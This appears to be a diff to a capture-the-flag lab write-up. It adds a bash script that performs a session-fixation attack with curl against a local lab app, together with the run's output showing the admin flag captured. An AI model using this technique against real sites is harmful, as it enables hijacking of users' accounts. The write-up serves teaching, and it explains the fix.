@@ -134,6 +134,42 @@ $ python3 solves/s28_fixation.py
 
 **Why it works:** Login upgraded the privilege attached to an ID that the attacker already knew. The fix is to rotate the ID on login (`session.regenerate()` / `session_regenerate_id(true)`) and never accept IDs from URLs or unknown IDs from clients.
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s28 -->
+_File: `challenges/web/scripts/lab/solves/s28_fixation.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 28 Session fixation from a Kali terminal: the app adopts ?sid=; the victim (simulated with its own cookie jar)
+# logs in with our ID; we reuse the same ID.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; V=/tmp/wk/victim.jar; rm -f $V
+curl -si "$T/fix/start?sid=attacker-chosen-123" | grep -i 'set-cookie'
+curl -s -c $V -b $V "$T/fix/start?sid=attacker-chosen-123" >/dev/null
+curl -s -c $V -b $V -X POST -d user=admin -d 'password=admin-Pa55!' $T/fix/login | jq -c .
+echo "[*] victim's SID after login: $(awk '$6=="SID"{print $7}' $V)"
+curl -s -b 'SID=attacker-chosen-123' $T/fix/profile | tee /tmp/wk/w28; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w28 | head -1)"
+```
+<!-- END demo-kali s28 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s28 -->
+```text
+$ bash solves/s28_fixation.sh
+Set-Cookie: SID=attacker-chosen-123; Path=/
+{"ok":true}
+[*] victim's SID after login: attacker-chosen-123
+{"secret":"FLAG{rotate_session_on_login}","user":"admin"}
+
+[+] FLAG: FLAG{rotate_session_on_login}
+```
+<!-- END demo-kali-output s28 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
